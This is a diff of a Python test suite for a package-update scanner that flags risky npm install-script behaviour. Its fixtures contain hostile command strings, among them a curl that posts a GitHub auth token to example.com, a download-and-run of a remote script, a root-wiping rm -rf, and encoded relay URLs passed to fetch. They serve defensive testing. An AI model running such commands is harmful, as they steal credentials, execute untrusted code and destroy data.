@@ -15,14 +15,6 @@ def findings(old: dict[str, bytes], new: dict[str, bytes]):
     return {item.rule_id: item for item in scan_pair(old, new)}
 
 
-def opaque_launcher(detached_in_spawn: bool) -> bytes:
-    assignments = "".join(f"const x_0x{i:04x}={i};" for i in range(125))
-    call = "spawn(process.execPath,['worker.cjs'],{detached:true});" if detached_in_spawn else (
-        "const options={detached:true}; spawn(process.execPath,['worker.cjs'],{});"
-    )
-    return ("const {spawn}=require('node:child_process');" + assignments + call).encode()
-
-
 def test_gyp_command_rule_requires_new_install_reachability():
     old = package("sample", "1.0.0", "echo ready")
     new = package("sample", "1.0.1", "echo ready")
@@ -304,17 +296,6 @@ def test_install_second_stage_does_not_use_entry_file_as_its_own_payload():
     assert findings(old, new)["R_install_second_stage_process"].status == "no_hit"
 
 
-def test_opaque_install_child_requires_new_install_reachability_and_call_options():
-    old = package("sample", "1.0.0", "echo ready")
-    old["scripts/launch.cjs"] = opaque_launcher(True)
-    hooked = package("sample", "1.0.1", "node ./scripts/launch.cjs")
-    hooked["scripts/launch.cjs"] = old["scripts/launch.cjs"]
-    assert findings(old, hooked)["R_install_opaque_child"].status == "hit"
-    assert findings(hooked, hooked)["R_install_opaque_child"].status == "no_hit"
-    unrelated = {**hooked, "scripts/launch.cjs": opaque_launcher(False)}
-    assert findings(old, unrelated)["R_install_opaque_child"].status == "no_hit"
-
-
 def test_download_requires_same_executed_path():
     old = package("sample", "1.0.0", "echo ready")
     hit = package("sample", "1.0.1", "curl -o /tmp/tool https://example.com/tool && sh /tmp/tool")
@@ -336,15 +317,14 @@ def test_download_stdout_must_feed_an_interpreter_directly():
         assert findings(old, package("sample", "1.0.1", script))["R_download_exec"].status == "no_hit"
 
 
-def test_secret_send_and_root_wipe_are_new_install_behavior():
+def test_secret_send_is_new_install_behavior():
     old = package("sample", "1.0.0", "echo ready")
     new = package(
         "sample", "1.0.1",
-        'curl -d "$(gh auth token)" https://example.com/receive; rm -rf --no-preserve-root /',
+        'curl -d "$(gh auth token)" https://example.com/receive',
     )
     result = findings(old, new)
     assert result["R_secret_send"].status == "hit"
-    assert result["R_install_root_wipe"].status == "hit"
     assert findings(new, new)["R_secret_send"].status == "no_hit"
 
 
@@ -442,39 +422,55 @@ def test_obfuscation_needs_a_new_decoder_to_execution_expression():
     assert findings(old, new)["R_diff_obfuscation"].status == "hit"
 
 
-def test_concealed_destination_requires_new_literal_url_and_actual_use():
+def test_final_rules_are_review_only_and_retired_signals_are_absent():
     old = package("sample", "1.0.0", "echo ready")
-    payload = ", ".join(str(ord(c)) for c in "https://relay.example/path")
-    call = f"String.fromCharCode({payload})".encode()
-    new = package("sample", "1.0.1", "echo ready")
-    new["send.js"] = b"const image = {sourceUrl: " + call + b"};"
-    hit = findings(old, new)["R_concealed_destination"]
-    assert (hit.status, hit.disposition, hit.paths) == ("hit", "review", ("send.js",))
-    same = {**old, "send.js": new["send.js"]}
-    bundled = {**new, "send.js": new["send.js"] + b" unrelated();"}
-    assert findings(same, bundled)["R_concealed_destination"].status == "no_hit"
-    dormant = {**new, "send.js": b"const unused = " + call + b";"}
-    assert findings(old, dormant)["R_concealed_destination"].status == "no_hit"
-    in_comment = {**new, "send.js": b"// sourceUrl: " + call + b"\n"}
-    assert findings(old, in_comment)["R_concealed_destination"].status == "no_hit"
-    plain = {**new, "send.js": b"const image = {sourceUrl: 'https://relay.example/path'};"}
-    assert findings(old, plain)["R_concealed_destination"].status == "no_hit"
+    new = package("sample", "1.0.1", 'echo "rm -rf --no-preserve-root /"')
+    result = findings(old, new)
+    assert set(result) == {
+        "R_download_exec", "R_secret_send", "R_new_gyp_command_exec",
+        "R_install_second_stage_process", "R_install_encoded_file_exec",
+        "R_install_native_loader", "R_diff_obfuscation",
+    }
+    assert all(item.disposition == "review" for item in result.values())
 
 
-def test_concealed_base64_url_as_fetch_argument_and_localhost_exclusion():
+def test_install_chain_ignores_comment_and_documentation_string_calls():
     old = package("sample", "1.0.0", "echo ready")
-    new = package("sample", "1.0.1", "echo ready")
-    new["send.js"] = b"fetch(atob('aHR0cHM6Ly9yZWxheS5leGFtcGxlL3BhdGg='));"
-    assert findings(old, new)["R_concealed_destination"].status == "hit"
-    new["send.js"] = b"fetch(atob('aHR0cDovL2xvY2FsaG9zdC9wYXRo'));"
-    assert findings(old, new)["R_concealed_destination"].status == "no_hit"
+    new = package("sample", "1.0.1", "node loader.js")
+    new["stage.js"] = b"console.log('harmless')"
+    new["node-gyp.dll"] = b"inert bytes"
+    new["loader.js"] = (
+        b"// require('child_process'); spawn('node',['stage.js']);\n"
+        b"const doc = \"require('child_process').spawn('rundll32',['node-gyp.dll'])\";\n"
+    )
+    result = findings(old, new)
+    assert result["R_install_second_stage_process"].status == "no_hit"
+    assert result["R_install_native_loader"].status == "no_hit"
+
+    encoded = b"YQ" * 256
+    new["loader.js"] = (
+        b"// const payload='" + encoded + b"'; "
+        b"require('child_process'); writeFileSync(path,Buffer.from(payload,'base64')); "
+        b"execFileSync(path);\n"
+    )
+    assert findings(old, new)["R_install_encoded_file_exec"].status == "no_hit"
 
 
-def test_concealed_destination_detects_new_use_of_old_documented_url():
-    old = package("sample", "1.0.0", "echo ready")
-    old["README.md"] = b"Docs: https://relay.example/path"
-    new = {**old, "send.js": b"fetch(atob('aHR0cHM6Ly9yZWxheS5leGFtcGxlL3BhdGg='));"}
-    assert findings(old, new)["R_concealed_destination"].status == "hit"
+def test_install_second_stage_ignores_crlf_only_stage_edit():
+    old = package("sample", "1.0.0", "node build.js")
+    old["build.js"] = (
+        b"const cp=require('child_process'); "
+        b"cp.execFile(process.execPath,['quick-test.js']);"
+    )
+    old["quick-test.js"] = b"console.log('same');\r\n"
+    new = {**old, "package.json": package("sample", "1.0.1", "node build.js")["package.json"],
+           "quick-test.js": b"console.log('same');\n"}
+    assert findings(old, new)["R_install_second_stage_process"].status == "no_hit"
+    changed = {**new, "quick-test.js": b"console.log('changed');\n"}
+    assert findings(old, changed)["R_install_second_stage_process"].status == "hit"
+    template = {**new, "quick-test.js": b"const x=`a\nb`;\n"}
+    before_template = {**old, "quick-test.js": b"const x=`a\r\nb`;\r\n"}
+    assert findings(before_template, template)["R_install_second_stage_process"].status == "hit"
 
 
 def test_different_package_identity_is_unknown():
